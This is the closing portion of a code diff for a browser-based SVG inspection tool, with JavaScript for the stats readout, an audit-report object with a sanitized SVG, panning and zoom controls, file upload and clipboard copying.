+          <text x="26" y="33" fill="#E5E5E5" font-family="'JetBrains Mono', monospace" font-size="11.5">Zoom ${zoomPct}% | Pan (${Math.round(panX)}, ${Math.round(panY)})</text>
+          <text x="742" y="424" fill="${hudText}" font-family="'JetBrains Mono', monospace" font-size="11" text-anchor="end">Drag or Arrow Keys to Pan${hasMetadata ? ' | Editor Bloat Detected' : ''}</text>
+        `;
+
+        statBytes.textContent = `${rawBytes} B / ~${gzipEst} B`;
+        statNodes.textContent = `${nodeCount} elements${hasMetadata ? ' (+meta)' : ''}`;
+        statViewBox.textContent = vbStatus;
+        statViewBox.className = vbOk ? 'stat-val highlight' : 'stat-val danger';
+
+        statColor.textContent = colorStatus;
+        statColor.className = colorOk ? 'stat-val highlight' : 'stat-val';
+
+        if (flags.length === 0) {
+          statSecurity.textContent = 'Clean (0 flags)';
+          statSecurity.className = 'stat-val highlight';
+        } else {
+          statSecurity.textContent = `${flags.length} Risk(s): ${flags.slice(0, 2).join(', ')}`;
+          statSecurity.className = 'stat-val danger';
+        }
+
+        lastAuditReport = {
+          bytesRaw: rawBytes,
+          bytesGzipEstimate: gzipEst,
+          domNodes: nodeCount,
+          viewBox: vb,
+          hasViewBoxAttribute: Boolean(vbMatch),
+          hasEditorMetadata: hasMetadata,
+          colorMode: colorStatus,
+          securityFlags: flags,
+          sanitizedSvg: clean.trim()
+        };
+      }
+
+      presetSelect.addEventListener('change', () => {
+        const key = presetSelect.value;
+        if (PRESETS[key]) {
+          codeInput.value = PRESETS[key];
+          panX = 0;
+          panY = 0;
+          analyzeAndRender();
+        }
+      });
+
+      codeInput.addEventListener('input', () => {
+        clearTimeout(debounceTimer);
+        debounceTimer = setTimeout(analyzeAndRender, 40);
+      });
+
+      [bgSelect, colorSelect, gridToggle, boundsToggle].forEach(el => {
+        el.addEventListener('change', analyzeAndRender);
+      });
+      zoomSlider.addEventListener('input', analyzeAndRender);
+
+      if (fileInput) {
+        fileInput.addEventListener('change', e => {
+          const file = e.target && e.target.files ? e.target.files[0] : null;
+          if (!file || typeof FileReader === 'undefined') return;
+          const reader = new FileReader();
+          reader.onload = ev => {
+            if (ev && ev.target && typeof ev.target.result === 'string') {
+              codeInput.value = ev.target.result;
+              panX = 0;
+              panY = 0;
+              analyzeAndRender();
+            }
+          };
+          reader.readAsText(file);
+        });
+      }
+
+      liveSvg.addEventListener('pointerdown', e => {
+        isDragging = true;
+        lastClientX = e.clientX || 0;
+        lastClientY = e.clientY || 0;
+        if (liveSvg.setPointerCapture && e.pointerId !== undefined) {
+          try { liveSvg.setPointerCapture(e.pointerId); } catch (_) {}
+        }
+      });
+
+      liveSvg.addEventListener('pointermove', e => {
+        if (!isDragging) return;
+        const dx = (e.clientX || 0) - lastClientX;
+        const dy = (e.clientY || 0) - lastClientY;
+        lastClientX = e.clientX || 0;
+        lastClientY = e.clientY || 0;
+        panX = Math.max(-240, Math.min(240, panX + dx));
+        panY = Math.max(-160, Math.min(160, panY + dy));
+        analyzeAndRender();
+      });
+
+      function stopDrag(e) {
+        isDragging = false;
+        if (liveSvg.releasePointerCapture && e && e.pointerId !== undefined) {
+          try { liveSvg.releasePointerCapture(e.pointerId); } catch (_) {}
+        }
+      }
+      liveSvg.addEventListener('pointerup', stopDrag);
+      liveSvg.addEventListener('pointercancel', stopDrag);
+
+      liveSvg.addEventListener('keydown', e => {
+        const step = 16;
+        if (e.key === 'ArrowLeft') { e.preventDefault(); panX = Math.max(-240, panX - step); analyzeAndRender(); }
+        else if (e.key === 'ArrowRight') { e.preventDefault(); panX = Math.min(240, panX + step); analyzeAndRender(); }
+        else if (e.key === 'ArrowUp') { e.preventDefault(); panY = Math.max(-160, panY - step); analyzeAndRender(); }
+        else if (e.key === 'ArrowDown') { e.preventDefault(); panY = Math.min(160, panY + step); analyzeAndRender(); }
+        else if (e.key === 'Home') { e.preventDefault(); panX = 0; panY = 0; analyzeAndRender(); }
+      });
+
+      resetPanBtn.addEventListener('click', () => {
+        panX = 0;
+        panY = 0;
+        zoomSlider.value = '100';
+        analyzeAndRender();
+      });
+
+      function copyText(text, btn, defaultHtml) {
+        if (navigator.clipboard && navigator.clipboard.writeText) {
+          navigator.clipboard.writeText(text).then(() => {
+            btn.textContent = 'Copied to Clipboard!';
+            setTimeout(() => { btn.innerHTML = defaultHtml; }, 2000);
+          }).catch(() => fallbackCopy(text, btn, defaultHtml));
+        } else {
+          fallbackCopy(text, btn, defaultHtml);
+        }
+      }
+
+      function fallbackCopy(text, btn, defaultHtml) {
+        const ta = document.createElement('textarea');
+        ta.value = text;
+        ta.style.position = 'fixed';
+        ta.style.opacity = '0';
+        document.body.appendChild(ta);
+        ta.select();
+        try {
+          document.execCommand('copy');
+          btn.textContent = 'Copied to Clipboard!';
+          setTimeout(() => { btn.innerHTML = defaultHtml; }, 2000);
+        } catch (e) {
+          alert('Copy failed: ' + e.message);
+        }
+        document.body.removeChild(ta);
+      }
+
+      copyReportBtn.addEventListener('click', () => {
+        const json = JSON.stringify(lastAuditReport, null, 2);
+        copyText(json, copyReportBtn, 'Copy Audit JSON');
+      });
+
+      copySvgBtn.addEventListener('click', () => {
+        const cleaned = lastAuditReport.sanitizedSvg || codeInput.value;
+        copyText(cleaned, copySvgBtn, '<svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="9" y="9" width="13" height="13" rx="2" ry="2"></rect><path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"></path></svg> <span>Copy Sanitized SVG</span>');
+      });
+
+      codeInput.value = PRESETS.clean;
+      analyzeAndRender();
+    })();
+  </script>
+</body>
+</html>
